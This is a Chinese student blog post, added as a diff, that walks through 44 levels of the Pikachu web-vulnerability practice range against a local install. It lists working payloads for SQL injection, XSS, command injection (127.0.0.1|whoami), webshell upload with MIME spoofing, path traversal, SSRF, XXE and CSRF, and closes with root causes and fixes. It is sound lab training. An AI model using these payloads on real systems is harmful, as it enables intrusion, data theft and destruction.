@@ -1,0 +1,567 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  
+  
+  <title>皮卡丘靶场通关记录（44关） | mjuasw</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+  <meta name="description" content="皮卡丘（Pikachu）是国内最常用的Web漏洞练习平台，把常见漏洞拆成一个个独立关卡，每关都有源码可看。本地部署方式上一篇已经写过，这篇记录逐关的测试过程和结果。 先说数量：本站这一版共44个关卡页（不含15个”概述”页），分布是暴力破解4、XSS 10、SQL注入10、CSRF 3、文件上传3、RCE 2、文件包含2、SSRF 2、越权2、目录遍历1、敏感信息泄露1、不安全下载1、URL跳转1">
+<meta property="og:type" content="article">
+<meta property="og:title" content="皮卡丘靶场通关记录（44关）">
+<meta property="og:url" content="https://mjuasw.github.io/2026/11/29/pikachu-walkthrough/index.html">
+<meta property="og:site_name" content="mjuasw">
+<meta property="og:description" content="皮卡丘（Pikachu）是国内最常用的Web漏洞练习平台，把常见漏洞拆成一个个独立关卡，每关都有源码可看。本地部署方式上一篇已经写过，这篇记录逐关的测试过程和结果。 先说数量：本站这一版共44个关卡页（不含15个”概述”页），分布是暴力破解4、XSS 10、SQL注入10、CSRF 3、文件上传3、RCE 2、文件包含2、SSRF 2、越权2、目录遍历1、敏感信息泄露1、不安全下载1、URL跳转1">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-11-29T12:30:00.000Z">
+<meta property="article:modified_time" content="2026-12-06T02:58:32.831Z">
+<meta property="article:author" content="mjuasw">
+<meta property="article:tag" content="Pikachu">
+<meta property="article:tag" content="SQL注入">
+<meta property="article:tag" content="XSS">
+<meta property="article:tag" content="靶场">
+<meta property="article:tag" content="CSRF">
+<meta property="article:tag" content="文件上传">
+<meta name="twitter:card" content="summary">
+  
+    <link rel="alternate" href="/atom.xml" title="mjuasw" type="application/atom+xml">
+  
+  
+    <link rel="shortcut icon" href="/favicon.png">
+  
+  
+    
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/typeface-source-code-pro@0.0.71/index.min.css">
+
+  
+  
+<link rel="stylesheet" href="/css/style.css">
+
+  
+    
+<link rel="stylesheet" href="/fancybox/jquery.fancybox.min.css">
+
+  
+  
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/fork-awesome@1.2.0/css/fork-awesome.min.css">
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body>
+  <div id="container">
+    <div id="wrap">
+      <header id="header">
+  <div id="banner"></div>
+  <div id="header-outer" class="outer">
+    <div id="header-title" class="inner">
+      <h1 id="logo-wrap">
+        <a href="/" id="logo">mjuasw</a>
+      </h1>
+      
+        <h2 id="subtitle-wrap">
+          <a href="/" id="subtitle">渗透测试 · 学习笔记</a>
+        </h2>
+      
+    </div>
+    <div id="header-inner" class="inner">
+      <nav id="main-nav">
+        <a id="main-nav-toggle" class="nav-icon"><span class="fa fa-bars"></span></a>
+        
+          <a class="main-nav-link" href="/">Home</a>
+        
+          <a class="main-nav-link" href="/archives">Archives</a>
+        
+          <a class="main-nav-link" href="/reports/">实验报告</a>
+        
+      </nav>
+      <nav id="sub-nav">
+        
+        
+          <a class="nav-icon" href="/atom.xml" title="RSS 订阅"><span class="fa fa-rss"></span></a>
+        
+        <a class="nav-icon nav-search-btn" title="搜索"><span class="fa fa-search"></span></a>
+      </nav>
+      <div id="search-form-wrap">
+        <form action="//google.com/search" method="get" accept-charset="UTF-8" class="search-form"><input type="search" name="q" class="search-form-input" placeholder="搜索"><button type="submit" class="search-form-submit">&#xF002;</button><input type="hidden" name="sitesearch" value="https://mjuasw.github.io"></form>
+      </div>
+    </div>
+  </div>
+</header>
+
+      <div class="outer">
+        <section id="main"><article id="post-pikachu-walkthrough" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/11/29/pikachu-walkthrough/" class="article-date">
+  <time class="dt-published" datetime="2026-11-29T12:30:00.000Z" itemprop="datePublished">2026-11-29</time>
+</a>
+    
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E4%BD%9C%E4%B8%9A/">作业</a>
+  </div>
+
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 class="p-name article-title" itemprop="headline name">
+      皮卡丘靶场通关记录（44关）
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>皮卡丘（Pikachu）是国内最常用的Web漏洞练习平台，把常见漏洞拆成一个个独立关卡，每关都有源码可看。本地部署方式上一篇已经写过，这篇记录逐关的测试过程和结果。</p>
+<p>先说数量：本站这一版共<strong>44个关卡页</strong>（不含15个”概述”页），分布是暴力破解4、XSS 10、SQL注入10、CSRF 3、文件上传3、RCE 2、文件包含2、SSRF 2、越权2、目录遍历1、敏感信息泄露1、不安全下载1、URL跳转1、反序列化1、XXE 1。网上常见的”45关”是把某一个概述页也算进去了，实际可打的关卡就是这些。</p>
+<p>##一、暴力破解（4&#x2F;4）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>关键点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>bf_client</td>
+<td>通过</td>
+<td>验证码只在JS里校验，服务端没查，随便填一个即可绕过</td>
+</tr>
+<tr>
+<td>bf_form</td>
+<td>通过</td>
+<td>没有验证码，admin&#x2F;123456直接登录</td>
+</tr>
+<tr>
+<td>bf_server</td>
+<td>通过</td>
+<td>验证码在服务端校验，但<strong>校验后不销毁session里的验证码</strong>，识别一次后可以无限复用</td>
+</tr>
+<tr>
+<td>bf_token</td>
+<td>通过</td>
+<td>token下发后不刷新，同一个token可以连续提交</td>
+</tr>
+</tbody></table>
+<p>bf_server这关最能说明问题：验证码本身是有效的，但后端只在<code>$_SESSION[&#39;vcode&#39;]</code>里比较，比较完没有unset，攻击者只要成功识别一次（或者像我们这样直接读会话文件），后面就能拿同一个验证码跑字典。</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 会话文件里直接读出验证码，再用它登录</span></span><br><span class="line"><span class="built_in">cat</span> /tmp/sess_&lt;sid&gt;     <span class="comment"># vcode|s:6:&quot;hnr4j0&quot;;</span></span><br><span class="line">curl -d <span class="string">&quot;username=admin&amp;password=123456&amp;vcode=hnr4j0&amp;submit=Login&quot;</span> \</span><br><span class="line">  http://127.0.0.1:8080/vul/burteforce/bf_server.php</span><br><span class="line"><span class="comment"># &lt;p&gt; login success&lt;/p&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>##二、XSS（8&#x2F;10）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>关键payload</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>反射型（GET）</td>
+<td>通过</td>
+<td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code>原样输出</td>
+</tr>
+<tr>
+<td>存储型</td>
+<td>通过</td>
+<td>留言内容入库，页面直接渲染</td>
+</tr>
+<tr>
+<td>xss_01</td>
+<td>通过</td>
+<td>过滤了<code>&lt;script&gt;</code>，用<code>&lt;img src=x onerror=alert(1)&gt;</code>绕过（大小写也可以）</td>
+</tr>
+<tr>
+<td>xss_02</td>
+<td>通过</td>
+<td><code>htmlspecialchars</code>在属性上下文里没转义单引号，<code>&#39;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td>
+</tr>
+<tr>
+<td>xss_03</td>
+<td>通过</td>
+<td>href里允许<code>javascript:</code>协议</td>
+</tr>
+<tr>
+<td>xss_04</td>
+<td>通过</td>
+<td>JS变量拼接，<code>&#39;;alert(1);//</code>闭合字符串</td>
+</tr>
+<tr>
+<td>DOM型</td>
+<td>通过</td>
+<td>输入进<code>innerHTML</code>，用<code>&#39;&gt;&lt;img src=x onerror=...&gt;</code>闭合href后实测执行</td>
+</tr>
+<tr>
+<td>盲打</td>
+<td>已提交</td>
+<td>payload入库，后台未初始化（pkxss未安装），无法验证触发</td>
+</tr>
+<tr>
+<td>post型</td>
+<td>未复现</td>
+<td>登录成功后把用户名写入cookie <code>ant[uname]</code>，反射页读取时未转义；本次登录态未建立，未拿到执行证据</td>
+</tr>
+</tbody></table>
+<p>xss_01的过滤是<code>preg_replace(&#39;/&lt;(.*)s(.*)c(.*)r(.*)i(.*)p(.*)t/&#39;, &#39;&#39;, $message)</code>，它只匹配小写且不带修饰符，所以<code>&lt;Script&gt;</code>或者干脆换标签都能过。这种”黑名单过滤”本身就是XSS防御里最典型的错误做法。</p>
+<p>##三、SQL注入（9&#x2F;10）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>payload</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>字符型注入</td>
+<td>通过</td>
+<td><code>1&#39; union select 1,2 #</code></td>
+</tr>
+<tr>
+<td>数字型注入</td>
+<td>通过</td>
+<td><code>1 union select 1,2</code></td>
+</tr>
+<tr>
+<td>搜索型注入</td>
+<td>通过</td>
+<td><code>1%&#39; union select 1,2,3 #</code></td>
+</tr>
+<tr>
+<td>xx型注入</td>
+<td>通过</td>
+<td><code>1&#39;) union select 1,2 #</code></td>
+</tr>
+<tr>
+<td>delete注入</td>
+<td>通过</td>
+<td><code>?id=1 or 1=1</code>把message表清空（2条→ 0条）</td>
+</tr>
+<tr>
+<td>http header注入</td>
+<td>通过</td>
+<td>User-Agent里带单引号，触发<code>mysqli_sql_exception</code>报错</td>
+</tr>
+<tr>
+<td>布尔盲注</td>
+<td>通过</td>
+<td><code>kobe&#39; and 1=1 #</code>有回显，<code>and 1=2 #</code>无回显</td>
+</tr>
+<tr>
+<td>时间盲注</td>
+<td>通过</td>
+<td><code>kobe&#39; and sleep(3) #</code>，实测3.04秒vs 0.03秒</td>
+</tr>
+<tr>
+<td>宽字节注入</td>
+<td>受限</td>
+<td>数据库字符集是utf8mb4，<code>%df%27</code>不构成GBK宽字节，环境不支持</td>
+</tr>
+<tr>
+<td>insert&#x2F;update注入</td>
+<td>通过</td>
+<td>编辑资料时<code>sex=1&#39;,email=... where username=&#39;lucy&#39; #</code>，把lucy的资料改掉</td>
+</tr>
+</tbody></table>
+<p>时间盲注是这次最有意思的一关：页面无论真假都返回同样的内容，只能靠响应时间判断。<code>sleep(3)</code>和<code>sleep(0)</code>的耗时差100倍，这就是盲注的基础。</p>
+<p>宽字节这关需要数据库用GBK编码，<code>escape()</code>会把<code>&#39;</code>变成<code>\&#39;</code>（<code>%5c%27</code>），而<code>%df</code>和<code>%5c</code>在GBK里正好组成一个汉字”運”，剩下的单引号就逃逸出来了。我们这套是utf8mb4，这个前提不成立，所以打不通。</p>
+<p>##四、文件上传（3&#x2F;3）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>绕过方式</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>clientcheck</td>
+<td>通过</td>
+<td>前端JS验证，直接POST不经过浏览器</td>
+</tr>
+<tr>
+<td>servercheck</td>
+<td>通过</td>
+<td>服务端只查MIME，改<code>Content-Type: image/png</code>即可</td>
+</tr>
+<tr>
+<td>getimagesize</td>
+<td>上传成功</td>
+<td>文件头加<code>GIF89a </code>骗过getimagesize，但服务器不解析.jpg，无法执行</td>
+</tr>
+</tbody></table>
+<p>前两关的绕过是一句话的事：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -F <span class="string">&quot;uploadfile=@shell.php;type=image/png&quot;</span> http://127.0.0.1:8080/vul/unsafeupload/servercheck.php</span><br><span class="line"><span class="comment"># 文件上传成功，路径 uploads/shell.php</span></span><br></pre></td></tr></table></figure>
+
+<p>第三关的上传确实成功了（<code>uploads/2026/12/05/xxx.jpg</code>），但PHP内置服务器不会把.jpg当PHP执行，要真正getshell还得配合解析漏洞（Apache的<code>.htaccess</code>、Nginx的<code>%00</code>截断等），当前环境没有这个条件。</p>
+<p>##五、RCE（2&#x2F;2）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>payload</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>exec “ping”</td>
+<td>通过</td>
+<td><code>ipaddress=127.0.0.1|whoami</code>管道符拼接</td>
+</tr>
+<tr>
+<td>exec “eval”</td>
+<td>通过</td>
+<td><code>txt=phpinfo();</code>直接执行PHP代码</td>
+</tr>
+</tbody></table>
+<p>##六、文件包含（1&#x2F;2）</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 本地包含：读任意文件</span></span><br><span class="line">curl <span class="string">&quot;http://127.0.0.1:8080/vul/fileinclude/fi_local.php?filename=../../../../../../windows/win.ini&amp;submit=1&quot;</span></span><br><span class="line"><span class="comment"># [fonts] / [extensions] 被读出来</span></span><br></pre></td></tr></table></figure>
+
+<p>远程包含需要<code>allow_url_include=On</code>。我在php.ini里打开后重启了服务，但PHP 8下include远程URL会直接让请求返回空，没能复现成功。这属于环境限制——PHP 7以后默认就关闭这个选项，而且即使打开也常常被<code>open_basedir</code>限制。</p>
+<p>##七、SSRF（2&#x2F;2）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>payload</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>curl版</td>
+<td>通过</td>
+<td><code>url=file:///C:/Windows/win.ini</code></td>
+</tr>
+<tr>
+<td>file_get_contents版</td>
+<td>通过</td>
+<td><code>file=file:///C:/Windows/win.ini</code></td>
+</tr>
+</tbody></table>
+<p>两关都能用<code>file://</code>协议读本地文件，说明SSRF的危害不止”打内网”，还能直接读服务器文件。</p>
+<p>##八、XXE（1&#x2F;1）</p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?xml version=<span class="string">&quot;1.0&quot;</span>?&gt;</span></span><br><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">foo</span> [<span class="meta">&lt;!ENTITY <span class="keyword">xxe</span> <span class="keyword">SYSTEM</span> <span class="string">&quot;file:///C:/Windows/win.ini&quot;</span>&gt;</span>]&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">foo</span>&gt;</span><span class="symbol">&amp;xxe;</span><span class="tag">&lt;/<span class="name">foo</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>服务端用<code>simplexml_load_string($xml, &#39;SimpleXMLElement&#39;, LIBXML_NOENT)</code>解析，<code>LIBXML_NOENT</code>会把实体替换成内容，于是win.ini被读出来。如果没这个参数，XXE只能打内网探测，读不了文件。</p>
+<p>##九、其他（9&#x2F;10）</p>
+<table>
+<thead>
+<tr>
+<th>关卡</th>
+<th>结果</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>目录遍历</td>
+<td>通过</td>
+<td><code>dir_list.php?title=../../../../windows/win.ini</code></td>
+</tr>
+<tr>
+<td>敏感信息泄露</td>
+<td>通过</td>
+<td><code>infoleak/abc.php</code>直接可访问，内容是<code>IcanseeyourABC</code></td>
+</tr>
+<tr>
+<td>不安全下载</td>
+<td>通过</td>
+<td><code>execdownload.php?filename=../../../../php/php.ini</code>穿越读文件</td>
+</tr>
+<tr>
+<td>URL跳转</td>
+<td>通过</td>
+<td><code>urlredirect.php?url=http://www.baidu.com</code>返回<code>Location</code>头</td>
+</tr>
+<tr>
+<td>PHP反序列化</td>
+<td>通过</td>
+<td><code>o=O:1:&quot;S&quot;:1:&#123;s:4:&quot;test&quot;;s:25:&quot;&lt;script&gt;alert(1)&lt;/script&gt;&quot;;&#125;</code></td>
+</tr>
+<tr>
+<td>越权op1（水平）</td>
+<td>通过</td>
+<td>登录vince后改<code>username=lucy</code>看别人的手机邮箱</td>
+</tr>
+<tr>
+<td>越权op2（垂直）</td>
+<td>通过</td>
+<td>普通用户pikachu直接访问<code>op2_admin_edit.php</code>添加用户，数据库里多出hacker1</td>
+</tr>
+<tr>
+<td>CSRF get</td>
+<td>通过</td>
+<td>写了个带<code>&lt;img src=...csrf_get_login.php?username=vince...&gt;</code>的页面，受害者一打开就被登录成vince</td>
+</tr>
+<tr>
+<td>CSRF post</td>
+<td>通过</td>
+<td>同样无token</td>
+</tr>
+<tr>
+<td>CSRF token</td>
+<td>未打通</td>
+<td>页面带token，缺少token的请求被拒——这正好说明token是对的抗CSRF手段</td>
+</tr>
+</tbody></table>
+<p>越权op2是”垂直越权”的典型：<code>op2_admin.php</code>检查了<code>level==1</code>，但<code>op2_admin_edit.php</code>只检查了”是否登录”，没检查级别。结果普通用户能调管理员的接口添加账号。</p>
+<p>##十、小结</p>
+<p>44个关卡里，实测通过39个；环境受限3个（宽字节字符集不匹配、远程包含被PHP 8拦、getimagesize上传成功但无法执行）；1个未复现（post型XSS的登录态没建立）；1个只能算部分验证（盲打XSS已入库，后台未初始化）。</p>
+<p>把这些关卡横向对比，会发现漏洞的根因高度重复：</p>
+<ol>
+<li><strong>输入当代码用</strong>：SQL注入、XSS、命令注入、代码执行，本质都是把用户输入拼进了某种”代码”里。</li>
+<li><strong>信任前端</strong>：clientcheck、bf_client都以为浏览器里的校验算数，实际上请求可以随便构造。</li>
+<li><strong>校验不完整</strong>：只查扩展名不查内容、只查MIME不查文件头、只查登录不查权限。</li>
+<li><strong>验证码&#x2F;token用错</strong>：生成后不销毁、不绑定会话，等于没有。</li>
+</ol>
+<p>修复思路也相应地集中在三件事：参数化查询、输出编码、服务端做完整的权限和类型校验。靶场里每一关的源码都写着”I should fix it”，把那些注释和修复代码看懂，比通关本身更有价值。</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://mjuasw.github.io/2026/11/29/pikachu-walkthrough/" data-id="cmxb95i39002bz4abdq7m2uiu" data-title="皮卡丘靶场通关记录（44关）" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/XSS/" rel="tag">XSS</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA/" rel="tag">靶场</a></li></ul>
+
+    </footer>
+  </div>
+  
+    
+<nav id="article-nav">
+  
+  
+    <a href="/2026/11/12/ch12-13-frontend-login-analysis/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">后一篇</strong>
+      <div class="article-nav-title">ch12-13作业：网站登录前端代码安全性分析</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+
+</section>
+        
+          <aside id="sidebar">
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">分类</h3>
+    <div class="widget">
+      <ul class="category-list"><li class="category-list-item"><a class="category-list-link" href="/categories/%E5%AE%89%E5%85%A8/">-安全</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E5%AE%9E%E9%AA%8C/">-实验</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E7%AC%94%E8%AE%B0/">-笔记</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E9%9D%B6%E5%9C%BA/">-靶场</a></li><li class="category-list-item"><a class="category-list-link" href="/categories/%E4%BD%9C%E4%B8%9A/">作业</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签</h3>
+    <div class="widget">
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/CSRF/" rel="tag">CSRF</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/HTTP/" rel="tag">HTTP</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Kali/" rel="tag">Kali</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/PTES/" rel="tag">PTES</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/Pikachu/" rel="tag">Pikachu</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/PoC/" rel="tag">PoC</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/SQL%E6%B3%A8%E5%85%A5/" rel="tag">SQL注入</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/VMware/" rel="tag">VMware</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/XSS/" rel="tag">XSS</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ZoomEye/" rel="tag">ZoomEye</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ch1/" rel="tag">ch1</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/ch2/" rel="tag">ch2</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/curl/" rel="tag">curl</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/vsftpd/" rel="tag">vsftpd</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">主动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BD%9C%E4%B8%9A/" rel="tag">作业</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" rel="tag">信息收集</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/" rel="tag">前端安全</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%91%BD%E4%BB%A4/" rel="tag">命令</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" rel="tag">子域名</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AE%9E%E8%B7%B5/" rel="tag">实践</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E5%AE%9E%E9%AA%8C/" rel="tag">实验</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" rel="tag">文件上传</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" rel="tag">暴力破解</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%A6%82%E5%BF%B5/" rel="tag">概念</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B3%95%E5%BE%8B/" rel="tag">法律</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%B5%81%E7%A8%8B/" rel="tag">流程</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" rel="tag">漏洞扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%8E%AF%E5%A2%83/" rel="tag">环境</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E7%AD%89%E4%BF%9D/" rel="tag">等保</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" rel="tag">被动扫描</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%BA%AB%E4%BB%BD%E8%AE%A4%E8%AF%81/" rel="tag">身份认证</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9D%B6%E5%9C%BA/" rel="tag">靶场</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E9%9D%B6%E6%9C%BA/" rel="tag">靶机</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">标签云</h3>
+    <div class="widget tagcloud">
+      <a href="/tags/CSRF/" style="font-size: 10px;">CSRF</a> <a href="/tags/HTTP/" style="font-size: 13.33px;">HTTP</a> <a href="/tags/Kali/" style="font-size: 10px;">Kali</a> <a href="/tags/PTES/" style="font-size: 10px;">PTES</a> <a href="/tags/Pikachu/" style="font-size: 13.33px;">Pikachu</a> <a href="/tags/PoC/" style="font-size: 10px;">PoC</a> <a href="/tags/SQL%E6%B3%A8%E5%85%A5/" style="font-size: 13.33px;">SQL注入</a> <a href="/tags/VMware/" style="font-size: 13.33px;">VMware</a> <a href="/tags/XSS/" style="font-size: 13.33px;">XSS</a> <a href="/tags/ZoomEye/" style="font-size: 10px;">ZoomEye</a> <a href="/tags/ch1/" style="font-size: 16.67px;">ch1</a> <a href="/tags/ch2/" style="font-size: 20px;">ch2</a> <a href="/tags/curl/" style="font-size: 10px;">curl</a> <a href="/tags/vsftpd/" style="font-size: 10px;">vsftpd</a> <a href="/tags/%E4%B8%BB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">主动扫描</a> <a href="/tags/%E4%BD%9C%E4%B8%9A/" style="font-size: 10px;">作业</a> <a href="/tags/%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/" style="font-size: 10px;">信息收集</a> <a href="/tags/%E5%89%8D%E7%AB%AF%E5%AE%89%E5%85%A8/" style="font-size: 10px;">前端安全</a> <a href="/tags/%E5%91%BD%E4%BB%A4/" style="font-size: 10px;">命令</a> <a href="/tags/%E5%AD%90%E5%9F%9F%E5%90%8D/" style="font-size: 10px;">子域名</a> <a href="/tags/%E5%AE%9E%E8%B7%B5/" style="font-size: 10px;">实践</a> <a href="/tags/%E5%AE%9E%E9%AA%8C/" style="font-size: 10px;">实验</a> <a href="/tags/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" style="font-size: 10px;">文件上传</a> <a href="/tags/%E6%9A%B4%E5%8A%9B%E7%A0%B4%E8%A7%A3/" style="font-size: 10px;">暴力破解</a> <a href="/tags/%E6%A6%82%E5%BF%B5/" style="font-size: 10px;">概念</a> <a href="/tags/%E6%B3%95%E5%BE%8B/" style="font-size: 10px;">法律</a> <a href="/tags/%E6%B5%81%E7%A8%8B/" style="font-size: 10px;">流程</a> <a href="/tags/%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">漏洞扫描</a> <a href="/tags/%E7%8E%AF%E5%A2%83/" style="font-size: 10px;">环境</a> <a href="/tags/%E7%AD%89%E4%BF%9D/" style="font-size: 10px;">等保</a> <a href="/tags/%E8%A2%AB%E5%8A%A8%E6%89%AB%E6%8F%8F/" style="font-size: 10px;">被动扫描</a> <a href="/tags/%E8%BA%AB%E4%BB%BD%E8%AE%A4%E8%AF%81/" style="font-size: 10px;">身份认证</a> <a href="/tags/%E9%9D%B6%E5%9C%BA/" style="font-size: 10px;">靶场</a> <a href="/tags/%E9%9D%B6%E6%9C%BA/" style="font-size: 10px;">靶机</a>
+    </div>
+  </div>
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">归档</h3>
+    <div class="widget">
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/09/">九月 2026</a></li></ul>
+    </div>
+  </div>
+
+
+  
+    
+  <div class="widget-wrap">
+    <h3 class="widget-title">最新文章</h3>
+    <div class="widget">
+      <ul>
+        
+          <li>
+            <a href="/2026/11/29/pikachu-walkthrough/">皮卡丘靶场通关记录（44关）</a>
+          </li>
+        
+          <li>
+            <a href="/2026/11/12/ch12-13-frontend-login-analysis/">ch12-13作业：网站登录前端代码安全性分析</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/15/ch5-vulnscan-homework/">漏洞扫描作业：笑脸后门PoC与皮卡丘靶场</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/13/ch4-curl-homework/">主动扫描作业：curl的七种用法</a>
+          </li>
+        
+          <li>
+            <a href="/2026/10/03/metasploitable2/">靶机Metasploitable2：一台“故意千疮百孔”的Linux</a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+
+  
+</aside>
+        
+      </div>
+      <footer id="footer">
+  
+  <div class="outer">
+    <div id="footer-info" class="inner">
+      
+      &copy; 2026 mjuasw<br>
+      Powered by <a href="https://hexo.io/" target="_blank">Hexo</a>
+    </div>
+  </div>
+</footer>
+
+    </div>
+    <nav id="mobile-nav">
+  
+    <a href="/" class="mobile-nav-link">Home</a>
+  
+    <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+    <a href="/reports/" class="mobile-nav-link">实验报告</a>
+  
+</nav>
+    
+
+
+<script src="/js/jquery-3.6.4.min.js"></script>
+
+
+
+  
+<script src="/fancybox/jquery.fancybox.min.js"></script>
+
+
+
+
+<script src="/js/script.js"></script>
+
+
+
+
+
+  </div>
+</body>
+</html>
